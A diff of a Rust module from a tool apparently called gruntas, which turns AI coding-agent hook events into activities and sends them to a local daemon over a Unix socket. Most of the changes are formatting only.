@@ -38,11 +38,14 @@
 //! they run to the end rather than inside `GIVE_UP`, and a worktree that
 //! could not be made fails, as Claude Code needs it to.
 
-use crate::protocol::{Activity, Attendance, ClientFrame, PluginHarness, Registration, ServerFrame, UsageWindow, PROTOCOL_VERSION};
+use crate::daemon;
+use crate::protocol::{
+    Activity, Attendance, ClientFrame, PROTOCOL_VERSION, PluginHarness, Registration, ServerFrame,
+    UsageWindow,
+};
 use serde::Deserialize;
 use serde_json::Value;
 use std::io::{BufRead, BufReader, Read, Write};
-use crate::daemon;
 use std::path::{Path, PathBuf};
 use std::sync::atomic::{AtomicBool, Ordering};
 use std::time::Duration;
@@ -112,24 +115,51 @@ pub struct Session {
 #[derive(Debug, Clone, PartialEq)]
 pub enum HookEvent {
     /// `source`: `startup`, `resume`, `clear`, `compact`.
-    SessionStart { session: Session, source: Option<String> },
-    SessionEnd { session: Session },
+    SessionStart {
+        session: Session,
+        source: Option<String>,
+    },
+    SessionEnd {
+        session: Session,
+    },
     /// A tool call about to run: `PreToolUse`.
-    ToolStart { session: Session, tool_call_id: String, tool_name: String, input: Value },
+    ToolStart {
+        session: Session,
+        tool_call_id: String,
+        tool_name: String,
+        input: Value,
+    },
     /// And done: `PostToolUse`, or `PostToolUseFailure`.
-    ToolEnd { session: Session, tool_call_id: String, tool_name: String, input: Value },
+    ToolEnd {
+        session: Session,
+        tool_call_id: String,
+        tool_name: String,
+        input: Value,
+    },
     /// The turn's end. `active`: the harness is already carrying on from
     /// a Stop hook's answer (`stop_hook_active`).
-    Stop { session: Session, active: bool },
+    Stop {
+        session: Session,
+        active: bool,
+    },
     /// A permission prompt about to be shown: Claude Code's
     /// `PermissionRequest`, with the tool and its input (it carries no
     /// tool-use id).
-    PermissionRequest { session: Session, tool_name: Option<String>, input: Option<Value> },
+    PermissionRequest {
+        session: Session,
+        tool_name: Option<String>,
+        input: Option<Value>,
+    },
     /// A permission refused without a prompt: Claude Code's
     /// `PermissionDenied`.
-    PermissionDenied { session: Session },
+    PermissionDenied {
+        session: Session,
+    },
     /// The account's usage windows, from the Claude plugin's mod.
-    Usage { config_home: String, windows: Vec<UsageWindow> },
+    Usage {
+        config_home: String,
+        windows: Vec<UsageWindow>,
+    },
 }
 
 /// What the hook knows beside the payload.
@@ -185,35 +215,80 @@ pub fn harness(word: &str) -> Option<PluginHarness> {
 /// adds `model` and `turn_id`, and may send a null `transcript_path`), and
 /// the pi extension builds that shape from pi's events, so the harness
 /// changes nothing yet: it is here for where they part.
-pub fn normalise(_harness: PluginHarness, event: &str, payload: &Value) -> Result<Option<HookEvent>, String> {
+pub fn normalise(
+    _harness: PluginHarness,
+    event: &str,
+    payload: &Value,
+) -> Result<Option<HookEvent>, String> {
     let session = || -> Result<Session, String> {
-        let c = Common::deserialize(payload).map_err(|e| format!("a {event} payload without its session: {e}"))?;
-        Ok(Session { id: c.session_id, cwd: c.cwd, transcript_path: c.transcript_path })
+        let c = Common::deserialize(payload)
+            .map_err(|e| format!("a {event} payload without its session: {e}"))?;
+        Ok(Session {
+            id: c.session_id,
+            cwd: c.cwd,
+            transcript_path: c.transcript_path,
+        })
     };
-    let tool = || Tool::deserialize(payload).map_err(|e| format!("a {event} payload without its tool call: {e}"));
+    let tool = || {
+        Tool::deserialize(payload)
+            .map_err(|e| format!("a {event} payload without its tool call: {e}"))
+    };
     Ok(Some(match event {
-        "SessionStart" => HookEvent::SessionStart { session: session()?, source: payload.get("source").and_then(Value::as_str).map(String::from) },
-        "SessionEnd" => HookEvent::SessionEnd { session: session()? },
+        "SessionStart" => HookEvent::SessionStart {
+            session: session()?,
+            source: payload
+                .get("source")
+                .and_then(Value::as_str)
+                .map(String::from),
+        },
+        "SessionEnd" => HookEvent::SessionEnd {
+            session: session()?,
+        },
         "PreToolUse" => {
             let t = tool()?;
-            HookEvent::ToolStart { session: session()?, tool_call_id: t.tool_use_id, tool_name: t.tool_name, input: t.tool_input }
+            HookEvent::ToolStart {
+                session: session()?,
+                tool_call_id: t.tool_use_id,
+                tool_name: t.tool_name,
+                input: t.tool_input,
+            }
         }
         // A call that failed (a build or test that exited non-zero) ends
         // with `PostToolUseFailure` in Claude Code, not `PostToolUse`.
         "PostToolUse" | "PostToolUseFailure" => {
             let t = tool()?;
-            HookEvent::ToolEnd { session: session()?, tool_call_id: t.tool_use_id, tool_name: t.tool_name, input: t.tool_input }
+            HookEvent::ToolEnd {
+                session: session()?,
+                tool_call_id: t.tool_use_id,
+                tool_name: t.tool_name,
+                input: t.tool_input,
+            }
         }
-        "Stop" => HookEvent::Stop { session: session()?, active: payload.get("stop_hook_active").and_then(Value::as_bool).unwrap_or(false) },
+        "Stop" => HookEvent::Stop {
+            session: session()?,
+            active: payload
+                .get("stop_hook_active")
+                .and_then(Value::as_bool)
+                .unwrap_or(false),
+        },
         "PermissionRequest" => HookEvent::PermissionRequest {
             session: session()?,
-            tool_name: payload.get("tool_name").and_then(Value::as_str).map(String::from),
+            tool_name: payload
+                .get("tool_name")
+                .and_then(Value::as_str)
+                .map(String::from),
             input: payload.get("tool_input").cloned(),
         },
-        "PermissionDenied" => HookEvent::PermissionDenied { session: session()? },
+        "PermissionDenied" => HookEvent::PermissionDenied {
+            session: session()?,
+        },
         "usage" => {
-            let u = UsagePayload::deserialize(payload).map_err(|e| format!("a usage payload that is not one: {e}"))?;
-            HookEvent::Usage { config_home: u.config_home, windows: u.windows }
+            let u = UsagePayload::deserialize(payload)
+                .map_err(|e| format!("a usage payload that is not one: {e}"))?;
+            HookEvent::Usage {
+                config_home: u.config_home,
+                windows: u.windows,
+            }
         }
         _ => return Ok(None),
     }))
@@ -238,23 +313,70 @@ pub fn to_activity(harness: PluginHarness, event: &HookEvent, ctx: &Context) -> 
             transcript_path: session.transcript_path.clone(),
             attendance: ctx.attendance,
         })),
-        HookEvent::SessionEnd { session } => Some(Activity::Deregister { session_id: session.id.clone() }),
-        HookEvent::ToolStart { session, tool_call_id, input, .. } => Some(match heavy(input, ctx) {
-            true => Activity::HeavyStart { session_id: session.id.clone(), tool_call_id: tool_call_id.clone() },
-            false => Activity::Active { session_id: session.id.clone() },
+        HookEvent::SessionEnd { session } => Some(Activity::Deregister {
+            session_id: session.id.clone(),
         }),
-        HookEvent::ToolEnd { session, tool_call_id, tool_name, input } if heavy(input, ctx) => Some(Activity::HeavyEnd { session_id: session.id.clone(), tool_call_id: tool_call_id.clone(), prompt: prompted(harness, &session.id, tool_name, input) }),
+        HookEvent::ToolStart {
+            session,
+            tool_call_id,
+            input,
+            ..
+        } => Some(match heavy(input, ctx) {
+            true => Activity::HeavyStart {
+                session_id: session.id.clone(),
+                tool_call_id: tool_call_id.clone(),
+            },
+            false => Activity::Active {
+                session_id: session.id.clone(),
+            },
+        }),
+        HookEvent::ToolEnd {
+            session,
+            tool_call_id,
+            tool_name,
+            input,
+        } if heavy(input, ctx) => Some(Activity::HeavyEnd {
+            session_id: session.id.clone(),
+            tool_call_id: tool_call_id.clone(),
+            prompt: prompted(harness, &session.id, tool_name, input),
+        }),
         HookEvent::ToolEnd { tool_name, .. } if reports(tool_name) => None,
-        HookEvent::ToolEnd { session, tool_name, input, .. } => Some(Activity::ToolEnd { session_id: session.id.clone(), prompt: prompted(harness, &session.id, tool_name, input) }),
-        HookEvent::Stop { session, .. } => Some(Activity::TurnEnd { session_id: session.id.clone() }),
+        HookEvent::ToolEnd {
+            session,
+            tool_name,
+            input,
+            ..
+        } => Some(Activity::ToolEnd {
+            session_id: session.id.clone(),
+            prompt: prompted(harness, &session.id, tool_name, input),
+        }),
+        HookEvent::Stop { session, .. } => Some(Activity::TurnEnd {
+            session_id: session.id.clone(),
+        }),
         // Held for the phone (D12): Claude Code's prompts only, so only its
         // hook tells the tool.
-        HookEvent::PermissionRequest { session, tool_name, input } => {
+        HookEvent::PermissionRequest {
+            session,
+            tool_name,
+            input,
+        } => {
             let claude = harness == PluginHarness::Claude;
-            Some(Activity::PermissionRequest { session_id: session.id.clone(), tool_name: tool_name.clone().filter(|_| claude), tool_input: input.clone().filter(|_| claude) })
+            Some(Activity::PermissionRequest {
+                session_id: session.id.clone(),
+                tool_name: tool_name.clone().filter(|_| claude),
+                tool_input: input.clone().filter(|_| claude),
+            })
         }
-        HookEvent::PermissionDenied { session } => Some(Activity::Active { session_id: session.id.clone() }),
-        HookEvent::Usage { config_home, windows } => Some(Activity::Usage { config_home: config_home.clone(), windows: windows.clone() }),
+        HookEvent::PermissionDenied { session } => Some(Activity::Active {
+            session_id: session.id.clone(),
+        }),
+        HookEvent::Usage {
+            config_home,
+            windows,
+        } => Some(Activity::Usage {
+            config_home: config_home.clone(),
+            windows: windows.clone(),
+        }),
     }
 }
 
@@ -263,7 +385,11 @@ pub fn to_activity(harness: PluginHarness, event: &HookEvent, ctx: &Context) -> 
 /// Any separator before it counts (`__`, `.`, `/`), but not a longer name
 /// that ends the same way.
 fn reports(tool_name: &str) -> bool {
-    tool_name.strip_suffix("gruntas_report").is_some_and(|before| before.is_empty() || ["__", ".", "/"].iter().any(|sep| before.ends_with(sep)))
+    tool_name
+        .strip_suffix("gruntas_report")
+        .is_some_and(|before| {
+            before.is_empty() || ["__", ".", "/"].iter().any(|sep| before.ends_with(sep))
+        })
 }
 
 /// The one line a turn's end answers when the session did work it has not
@@ -287,7 +413,8 @@ pub fn block(report_due: bool, answered: &[gruntas_client::lists::Decision]) -> 
     if report_due {
         reason.push(REMINDER.to_string());
     }
-    (!reason.is_empty()).then(|| serde_json::json!({ "decision": "block", "reason": reason.join(" ") }).to_string())
+    (!reason.is_empty())
+        .then(|| serde_json::json!({ "decision": "block", "reason": reason.join(" ") }).to_string())
 }
 
 /// What the daemon answered an activity with, past taking it.
@@ -312,13 +439,17 @@ pub struct Answer {
 /// prompt the daemon may hold for it (D12): the call's end says the
 /// session's own dialog answered that prompt.
 fn prompted(harness: PluginHarness, session: &str, tool: &str, input: &Value) -> Option<String> {
-    (harness == PluginHarness::Claude).then(|| gruntas_client::permission::call_key(session, tool, input))
+    (harness == PluginHarness::Claude)
+        .then(|| gruntas_client::permission::call_key(session, tool, input))
 }
 
 /// Whether a tool call's input is a shell command on the heavy list: any
 /// tool's, Claude Code's `Bash` and Codex's alike, that has a `command`.
 fn heavy(input: &Value, ctx: &Context) -> bool {
-    input.get("command").and_then(Value::as_str).is_some_and(|c| crate::builds::listed(c, &ctx.heavy))
+    input
+        .get("command")
+        .and_then(Value::as_str)
+        .is_some_and(|c| crate::builds::listed(c, &ctx.heavy))
 }
 
 /// The heavy list config.json sets (`builds.heavy`), else the default
@@ -329,8 +460,14 @@ pub fn heavy_list(env: &dyn Fn(&str) -> String) -> Vec<String> {
         .ok()
         .and_then(|h| std::fs::read(h.join(gruntas_api::home::CONFIG)).ok())
         .and_then(|b| serde_json::from_slice::<Value>(&b).ok())
-        .and_then(|v| serde_json::from_value::<Vec<String>>(v.get("builds")?.get("heavy")?.clone()).ok());
-    crate::builds::BuildsConfig { heavy: set, ..Default::default() }.heavy_list()
+        .and_then(|v| {
+            serde_json::from_value::<Vec<String>>(v.get("builds")?.get("heavy")?.clone()).ok()
+        });
+    crate::builds::BuildsConfig {
+        heavy: set,
+        ..Default::default()
+    }
+    .heavy_list()
 }
 
 /// The account a hook of `harness` runs as: its config home.
@@ -343,7 +480,9 @@ pub fn config_home(harness: PluginHarness, env: &dyn Fn(&str) -> String) -> Opti
     // One account, one key: `/h/.claude/` and `/h/.claude` are the same.
     let home = match env(var) {
         v if !v.is_empty() => v,
-        _ => Some(env("HOME")).filter(|h| !h.is_empty()).map(|h| Path::new(&h).join(default).display().to_string())?,
+        _ => Some(env("HOME"))
+            .filter(|h| !h.is_empty())
+            .map(|h| Path::new(&h).join(default).display().to_string())?,
     };
     Some(match home.trim_end_matches('/') {
         "" => "/".to_string(),
@@ -362,7 +501,10 @@ pub fn harness_pid() -> Option<u32> {
             return None;
         }
         let (ppid, name) = process(pid)?;
-        if !matches!(name.as_str(), "sh" | "bash" | "dash" | "zsh" | "ksh" | "mksh" | "fish") {
+        if !matches!(
+            name.as_str(),
+            "sh" | "bash" | "dash" | "zsh" | "ksh" | "mksh" | "fish"
+        ) {
             return Some(pid);
         }
         pid = ppid;
@@ -376,14 +518,24 @@ fn process(pid: u32) -> Option<(u32, String)> {
     // `pid (name) state ppid …`; the name may hold anything, `)` too.
     let stat = std::fs::read_to_string(format!("/proc/{pid}/stat")).ok()?;
     let (open, close) = (stat.find('(')?, stat.rfind(')')?);
-    let ppid = stat.get(close + 1..)?.split_whitespace().nth(1)?.parse().ok()?;
+    let ppid = stat
+        .get(close + 1..)?
+        .split_whitespace()
+        .nth(1)?
+        .parse()
+        .ok()?;
     Some((ppid, stat.get(open + 1..close)?.to_string()))
 }
 
 /// Process `pid`'s parent and name.
 #[cfg(not(target_os = "linux"))]
 fn process(pid: u32) -> Option<(u32, String)> {
-    let out = std::process::Command::new("ps").args(["-o", "ppid=", "-o", "comm=", "-p", &pid.to_string()]).stdin(std::process::Stdio::null()).stderr(std::process::Stdio::null()).output().ok()?;
+    let out = std::process::Command::new("ps")
+        .args(["-o", "ppid=", "-o", "comm=", "-p", &pid.to_string()])
+        .stdin(std::process::Stdio::null())
+        .stderr(std::process::Stdio::null())
+        .output()
+        .ok()?;
     let line = String::from_utf8_lossy(&out.stdout);
     let (ppid, comm) = line.trim().split_once(char::is_whitespace)?;
     let name = comm.trim().rsplit('/').next()?.trim_start_matches('-');
@@ -393,7 +545,15 @@ fn process(pid: u32) -> Option<(u32, String)> {
 /// `cwd`'s origin remote, as git reads it (with its own hooks and
 /// fsmonitor off): none outside a repository or without one.
 pub fn repository(cwd: &str) -> Option<String> {
-    let out = gruntas_api::git::query(Path::new(cwd)).ok()?.env_remove("GIT_DIR").env_remove("GIT_WORK_TREE").args(["remote", "get-url", "origin"]).stderr(std::process::Stdio::null()).output().ok().filter(|o| o.status.success())?;
+    let out = gruntas_api::git::query(Path::new(cwd))
+        .ok()?
+        .env_remove("GIT_DIR")
+        .env_remove("GIT_WORK_TREE")
+        .args(["remote", "get-url", "origin"])
+        .stderr(std::process::Stdio::null())
+        .output()
+        .ok()
+        .filter(|o| o.status.success())?;
     Some(String::from_utf8_lossy(&out.stdout).trim().to_string()).filter(|u| !u.is_empty())
 }
 
@@ -409,8 +569,16 @@ pub fn attendance(harness: Option<u32>, env: &dyn Fn(&str) -> String) -> Attenda
     if passed_through(harness, env) {
         return Attendance::Attended;
     }
-    let own = std::fs::OpenOptions::new().read(true).custom_flags(libc::O_NOCTTY).open("/dev/tty").is_ok();
-    if own || harness.is_some_and(on_terminal) { Attendance::Attended } else { Attendance::Unattended }
+    let own = std::fs::OpenOptions::new()
+        .read(true)
+        .custom_flags(libc::O_NOCTTY)
+        .open("/dev/tty")
+        .is_ok();
+    if own || harness.is_some_and(on_terminal) {
+        Attendance::Attended
+    } else {
+        Attendance::Unattended
+    }
 }
 
 /// Whether `harness` is the process `gruntas run --passthrough` became, or,
@@ -423,13 +591,22 @@ fn passed_through(harness: Option<u32>, env: &dyn Fn(&str) -> String) -> bool {
 }
 
 /// `passed_through`, with each process's parent and name from `process`.
-fn passed_through_by(harness: Option<u32>, env: &dyn Fn(&str) -> String, process: &dyn Fn(u32) -> Option<(u32, String)>) -> bool {
-    let Ok(marked) = env(ATTENDED_PID).trim().parse::<u32>() else { return false };
+fn passed_through_by(
+    harness: Option<u32>,
+    env: &dyn Fn(&str) -> String,
+    process: &dyn Fn(u32) -> Option<(u32, String)>,
+) -> bool {
+    let Ok(marked) = env(ATTENDED_PID).trim().parse::<u32>() else {
+        return false;
+    };
     let Some(pid) = harness else { return false };
     if pid == marked {
         return true;
     }
-    let wrapper = |p: u32| process(p).is_some_and(|(_, name)| matches!(name.as_str(), "node" | "node-MainThread" | "bun"));
+    let wrapper = |p: u32| {
+        process(p)
+            .is_some_and(|(_, name)| matches!(name.as_str(), "node" | "node-MainThread" | "bun"))
+    };
     process(pid).is_some_and(|(ppid, _)| ppid == marked) && wrapper(marked)
 }
 
@@ -437,20 +614,33 @@ fn passed_through_by(harness: Option<u32>, env: &dyn Fn(&str) -> String, process
 /// `tty_nr` is not 0.
 #[cfg(target_os = "linux")]
 fn on_terminal(pid: u32) -> bool {
-    std::fs::read_to_string(format!("/proc/{pid}/stat")).ok().and_then(|stat| stat_tty(&stat)).is_some_and(|tty| tty != 0)
+    std::fs::read_to_string(format!("/proc/{pid}/stat"))
+        .ok()
+        .and_then(|stat| stat_tty(&stat))
+        .is_some_and(|tty| tty != 0)
 }
 
 /// A stat line's `tty_nr`, the fifth field after the name.
 #[cfg(target_os = "linux")]
 fn stat_tty(stat: &str) -> Option<i64> {
-    stat.get(stat.rfind(')')? + 1..)?.split_whitespace().nth(4)?.parse().ok()
+    stat.get(stat.rfind(')')? + 1..)?
+        .split_whitespace()
+        .nth(4)?
+        .parse()
+        .ok()
 }
 
 /// Whether process `pid` has a controlling terminal: ps names one, not `??`.
 #[cfg(not(target_os = "linux"))]
 fn on_terminal(pid: u32) -> bool {
-    let out = std::process::Command::new("ps").args(["-o", "tty=", "-p", &pid.to_string()]).stdin(std::process::Stdio::null()).stderr(std::process::Stdio::null()).output();
-    out.is_ok_and(|o| o.status.success() && !matches!(String::from_utf8_lossy(&o.stdout).trim(), "" | "?" | "??"))
+    let out = std::process::Command::new("ps")
+        .args(["-o", "tty=", "-p", &pid.to_string()])
+        .stdin(std::process::Stdio::null())
+        .stderr(std::process::Stdio::null())
+        .output();
+    out.is_ok_and(|o| {
+        o.status.success() && !matches!(String::from_utf8_lossy(&o.stdout).trim(), "" | "?" | "??")
+    })
 }
 
 /// Sends `activity` to the daemon on `socket` and waits for its answer:
@@ -458,7 +648,8 @@ fn on_terminal(pid: u32) -> bool {
 /// a daemon too old to know the frame closes the connection at once rather
 /// than leaving the hook to wait. Blocks: the caller bounds it (`GIVE_UP`).
 pub fn send(socket: &Path, cwd: &str, version: &str, activity: Activity) -> Result<Answer, String> {
-    let stream = std::os::unix::net::UnixStream::connect(socket).map_err(|e| format!("no daemon on {}: {e}", socket.display()))?;
+    let stream = std::os::unix::net::UnixStream::connect(socket)
+        .map_err(|e| format!("no daemon on {}: {e}", socket.display()))?;
     // A caller with no `GIVE_UP` of its own (the MCP server's report) is
     // never held by a stalled daemon.
     let _ = stream.set_read_timeout(Some(SEND_MOST));
@@ -468,7 +659,12 @@ pub fn send(socket: &Path, cwd: &str, version: &str, activity: Activity) -> Resu
 
 /// `send`, to the daemon `env` names, started when none runs: what
 /// `gruntas run claude --unattended` tells it of the session it started.
-pub fn tell(env: &dyn Fn(&str) -> String, cwd: &str, version: &str, activity: Activity) -> Result<Answer, String> {
+pub fn tell(
+    env: &dyn Fn(&str) -> String,
+    cwd: &str,
+    version: &str,
+    activity: Activity,
+) -> Result<Answer, String> {
     let socket = crate::daemon::socket(env)?;
     let stream = connect_or_start(env, &socket)?;
     let _ = stream.set_read_timeout(Some(SEND_MOST));
@@ -479,9 +675,18 @@ pub fn tell(env: &dyn Fn(&str) -> String, cwd: &str, version: &str, activity: Ac
 /// The daemon on `socket`, started when none runs: under its lock, as
 /// `daemon::ensure` starts it, from this very binary, its output to
 /// `host.log` in gruntas's home.
-fn connect_or_start(env: &dyn Fn(&str) -> String, socket: &Path) -> Result<std::os::unix::net::UnixStream, String> {
+fn connect_or_start(
+    env: &dyn Fn(&str) -> String,
+    socket: &Path,
+) -> Result<std::os::unix::net::UnixStream, String> {
     use std::os::unix::net::UnixStream;
-    let absent = |e: std::io::Error| if crate::daemon::absent(&e) { Ok(()) } else { Err(format!("no daemon on {}: {e}", socket.display())) };
+    let absent = |e: std::io::Error| {
+        if crate::daemon::absent(&e) {
+            Ok(())
+        } else {
+            Err(format!("no daemon on {}: {e}", socket.display()))
+        }
+    };
     match UnixStream::connect(socket) {
         Ok(s) => return Ok(s),
         Err(e) => absent(e)?,
@@ -493,9 +698,15 @@ fn connect_or_start(env: &dyn Fn(&str) -> String, socket: &Path) -> Result<std::
         Err(e) => absent(e)?,
     }
     let _ = std::fs::remove_file(socket);
-    let exe = std::env::current_exe().map_err(|e| format!("no daemon, and gruntas cannot find its own binary to start one: {e}"))?;
-    let log = gruntas_api::home::dir(env).map_err(|e| format!("no daemon, and none started: {}", e.fix()))?.join("host.log");
-    let mut child = crate::daemon::spawn_detached_without(&exe, &["host", "serve"], &log, HARNESS_ENV).map_err(|e| format!("no daemon, and none started: {e}"))?;
+    let exe = std::env::current_exe().map_err(|e| {
+        format!("no daemon, and gruntas cannot find its own binary to start one: {e}")
+    })?;
+    let log = gruntas_api::home::dir(env)
+        .map_err(|e| format!("no daemon, and none started: {}", e.fix()))?
+        .join("host.log");
+    let mut child =
+        crate::daemon::spawn_detached_without(&exe, &["host", "serve"], &log, HARNESS_ENV)
+            .map_err(|e| format!("no daemon, and none started: {e}"))?;
     let deadline = std::time::Instant::now() + START_WAIT;
     loop {
         match UnixStream::connect(socket) {
@@ -503,17 +714,29 @@ fn connect_or_start(env: &dyn Fn(&str) -> String, socket: &Path) -> Result<std::
             Err(e) => absent(e)?,
         }
         if let Ok(Some(status)) = child.try_wait() {
-            return Err(format!("the daemon it started exited as it started ({status}): {} says why", log.display()));
+            return Err(format!(
+                "the daemon it started exited as it started ({status}): {} says why",
+                log.display()
+            ));
         }
         if std::time::Instant::now() >= deadline {
-            return Err(format!("the daemon it started did not open {} within {} ms", socket.display(), START_WAIT.as_millis()));
+            return Err(format!(
+                "the daemon it started did not open {} within {} ms",
+                socket.display(),
+                START_WAIT.as_millis()
+            ));
         }
         std::thread::sleep(Duration::from_millis(5));
     }
 }
 
 /// The hello and `activity` on `stream`, and the daemon's answer.
-fn talk(stream: std::os::unix::net::UnixStream, cwd: &str, version: &str, activity: Activity) -> Result<Answer, String> {
+fn talk(
+    stream: std::os::unix::net::UnixStream,
+    cwd: &str,
+    version: &str,
+    activity: Activity,
+) -> Result<Answer, String> {
     talk_coded(stream, cwd, version, activity).map_err(|(code, why)| match code {
         Some(code) => format!("the daemon refused it: {why} ({code})"),
         None => why,
@@ -522,57 +745,140 @@ fn talk(stream: std::os::unix::net::UnixStream, cwd: &str, version: &str, activi
 
 /// `send`, a refusal keeping its code apart from its words, so a caller
 /// says it under that code (the lists' tools, lists-and-decisions D12).
-pub fn ask(socket: &Path, cwd: &str, version: &str, activity: Activity) -> Result<Answer, (Option<String>, String)> {
-    let stream = std::os::unix::net::UnixStream::connect(socket).map_err(|e| (None, format!("no daemon on {}: {e}", socket.display())))?;
+pub fn ask(
+    socket: &Path,
+    cwd: &str,
+    version: &str,
+    activity: Activity,
+) -> Result<Answer, (Option<String>, String)> {
+    let stream = std::os::unix::net::UnixStream::connect(socket)
+        .map_err(|e| (None, format!("no daemon on {}: {e}", socket.display())))?;
     let _ = stream.set_read_timeout(Some(SEND_MOST));
     let _ = stream.set_write_timeout(Some(SEND_MOST));
     talk_coded(stream, cwd, version, activity)
 }
 
-fn talk_coded(mut stream: std::os::unix::net::UnixStream, cwd: &str, version: &str, activity: Activity) -> Result<Answer, (Option<String>, String)> {
-    let hello = ClientFrame::Hello { protocol_version: PROTOCOL_VERSION, cwd: cwd.to_string(), gruntas_version: version.to_string(), answers_approvals: false, token: None, background: true };
+fn talk_coded(
+    mut stream: std::os::unix::net::UnixStream,
+    cwd: &str,
+    version: &str,
+    activity: Activity,
+) -> Result<Answer, (Option<String>, String)> {
+    let hello = ClientFrame::Hello {
+        protocol_version: PROTOCOL_VERSION,
+        cwd: cwd.to_string(),
+        gruntas_version: version.to_string(),
+        answers_approvals: false,
+        token: None,
+        background: true,
+    };
     let mut out = serde_json::to_vec(&hello).expect("a frame serializes");
     out.push(b'\n');
-    out.extend(serde_json::to_vec(&ClientFrame::Activity { id: 1, activity }).expect("a frame serializes"));
+    out.extend(
+        serde_json::to_vec(&ClientFrame::Activity { id: 1, activity }).expect("a frame serializes"),
+    );
     out.push(b'\n');
-    stream.write_all(&out).map_err(|e| (None, format!("the daemon did not take the frame: {e}")))?;
+    stream
+        .write_all(&out)
+        .map_err(|e| (None, format!("the daemon did not take the frame: {e}")))?;
     let _ = stream.shutdown(std::net::Shutdown::Write);
     for line in BufReader::new(stream).lines() {
-        let line = line.map_err(|e| (None, format!("the daemon's answer could not be read: {e}")))?;
+        let line =
+            line.map_err(|e| (None, format!("the daemon's answer could not be read: {e}")))?;
         match serde_json::from_str::<ServerFrame>(&line) {
-            Ok(ServerFrame::Activity { id: 1, error: None, task, report_due, list, answered, renewed, hold }) => return Ok(Answer { task: task.map(|t| *t), report_due, list: list.map(|l| *l), answered, renewed, hold }),
-            Ok(ServerFrame::Activity { id: 1, error: Some(e), .. }) => return Err((Some(e.code), e.message)),
-            Ok(ServerFrame::Refused { message, .. }) => return Err((None, format!("the daemon refused the hello: {message}"))),
+            Ok(ServerFrame::Activity {
+                id: 1,
+                error: None,
+                task,
+                report_due,
+                list,
+                answered,
+                renewed,
+                hold,
+            }) => {
+                return Ok(Answer {
+                    task: task.map(|t| *t),
+                    report_due,
+                    list: list.map(|l| *l),
+                    answered,
+                    renewed,
+                    hold,
+                });
+            }
+            Ok(ServerFrame::Activity {
+                id: 1,
+                error: Some(e),
+                ..
+            }) => return Err((Some(e.code), e.message)),
+            Ok(ServerFrame::Refused { message, .. }) => {
+                return Err((None, format!("the daemon refused the hello: {message}")));
+            }
             _ => {}
         }
     }
-    Err((None, "the daemon closed without answering (a gruntas too old to know the frame)".into()))
+    Err((
+        None,
+        "the daemon closed without answering (a gruntas too old to know the frame)".into(),
+    ))
 }
 
 /// A session's call on its daemon's lists and decisions (`LocalCall`), on
 /// `socket`: the daemon's reply, or its refusal's code and words. Waits for
 /// the answer up to `SEND_MOST` past the call's own wait; a daemon that
 /// says nothing by then is taken for one older than lists and decisions.
-pub fn lists(socket: &Path, cwd: &str, version: &str, call: gruntas_client::lists::LocalCall) -> Result<gruntas_client::lists::LocalReply, (String, String)> {
+pub fn lists(
+    socket: &Path,
+    cwd: &str,
+    version: &str,
+    call: gruntas_client::lists::LocalCall,
+) -> Result<gruntas_client::lists::LocalReply, (String, String)> {
     let wait = match &call {
-        gruntas_client::lists::LocalCall::Decisions { wait, .. } => Duration::from_secs((*wait).min(gruntas_client::lists::MAX_WAIT_SECONDS)),
+        gruntas_client::lists::LocalCall::Decisions { wait, .. } => {
+            Duration::from_secs((*wait).min(gruntas_client::lists::MAX_WAIT_SECONDS))
+        }
         _ => Duration::ZERO,
     };
     // One that waits asks once without first: a daemon too old to know the
     // frame is found within `SEND_MOST`, not a wait later.
-    if let gruntas_client::lists::LocalCall::Decisions { session, list, wait: 1.. } = &call {
-        lists(socket, cwd, version, gruntas_client::lists::LocalCall::Decisions { session: session.clone(), list: list.clone(), wait: 0 })?;
+    if let gruntas_client::lists::LocalCall::Decisions {
+        session,
+        list,
+        wait: 1..,
+    } = &call
+    {
+        lists(
+            socket,
+            cwd,
+            version,
+            gruntas_client::lists::LocalCall::Decisions {
+                session: session.clone(),
+                list: list.clone(),
+                wait: 0,
+            },
+        )?;
     }
     let gone = |why: String| ("no_daemon".to_string(), why);
-    let mut stream = std::os::unix::net::UnixStream::connect(socket).map_err(|e| gone(format!("no gruntas daemon on {}: {e}", socket.display())))?;
+    let mut stream = std::os::unix::net::UnixStream::connect(socket)
+        .map_err(|e| gone(format!("no gruntas daemon on {}: {e}", socket.display())))?;
     let _ = stream.set_read_timeout(Some(SEND_MOST + wait));
     let _ = stream.set_write_timeout(Some(SEND_MOST));
-    let hello = ClientFrame::Hello { protocol_version: PROTOCOL_VERSION, cwd: cwd.to_string(), gruntas_version: version.to_string(), answers_approvals: false, token: None, background: true };
+    let hello = ClientFrame::Hello {
+        protocol_version: PROTOCOL_VERSION,
+        cwd: cwd.to_string(),
+        gruntas_version: version.to_string(),
+        answers_approvals: false,
+        token: None,
+        background: true,
+    };
     let mut out = serde_json::to_vec(&hello).expect("a frame serializes");
     out.push(b'\n');
-    out.extend(serde_json::to_vec(&ClientFrame::Lists { id: 1, call }).expect("a frame serializes"));
+    out.extend(
+        serde_json::to_vec(&ClientFrame::Lists { id: 1, call }).expect("a frame serializes"),
+    );
     out.push(b'\n');
-    stream.write_all(&out).map_err(|e| gone(format!("the daemon did not take the call: {e}")))?;
+    stream
+        .write_all(&out)
+        .map_err(|e| gone(format!("the daemon did not take the call: {e}")))?;
     // Its side kept open: the daemon answers off its thread, and lets a
     // client that closed its side go first. A daemon too old to know the
     // frame skips it, so the call times out (the probe above, for a wait).
@@ -582,9 +888,19 @@ pub fn lists(socket: &Path, cwd: &str, version: &str, call: gruntas_client::list
             _ => gone(format!("the daemon's answer could not be read: {e}")),
         })?;
         match serde_json::from_str::<ServerFrame>(&line) {
-            Ok(ServerFrame::Lists { id: 1, error: None, reply }) => return Ok(reply.map(|r| *r).unwrap_or_default()),
-            Ok(ServerFrame::Lists { id: 1, error: Some(e), .. }) => return Err((e.code, e.message)),
-            Ok(ServerFrame::Refused { message, .. }) => return Err(gone(format!("the daemon refused the hello: {message}"))),
+            Ok(ServerFrame::Lists {
+                id: 1,
+                error: None,
+                reply,
+            }) => return Ok(reply.map(|r| *r).unwrap_or_default()),
+            Ok(ServerFrame::Lists {
+                id: 1,
+                error: Some(e),
+                ..
+            }) => return Err((e.code, e.message)),
+            Ok(ServerFrame::Refused { message, .. }) => {
+                return Err(gone(format!("the daemon refused the hello: {message}")));
+            }
             _ => {}
         }
     }
@@ -593,22 +909,52 @@ pub fn lists(socket: &Path, cwd: &str, version: &str, call: gruntas_client::list
 
 /// One hook's work, on the worker: what to print on stdout, if anything,
 /// and why it gave up, if it did.
